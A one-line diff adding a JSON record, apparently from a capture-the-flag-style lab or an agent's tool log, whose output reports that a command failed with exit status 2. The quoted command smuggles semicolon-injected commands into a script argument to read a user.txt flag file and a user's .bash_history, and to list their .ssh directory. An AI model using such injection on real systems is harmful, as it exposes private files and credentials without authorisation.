@@ -1,0 +1,1 @@
+{"output":"Command '/opt/cypher-stream/recover.sh creekside_inn;cat /home/relay/user.txt;printf \"\\n=== history ===\\n\";cat /home/relay/.bash_history;printf \"\\n=== ssh ===\\n\";ls -la /home/relay/.ssh 2>/dev/null' returned non-zero exit status 2."}
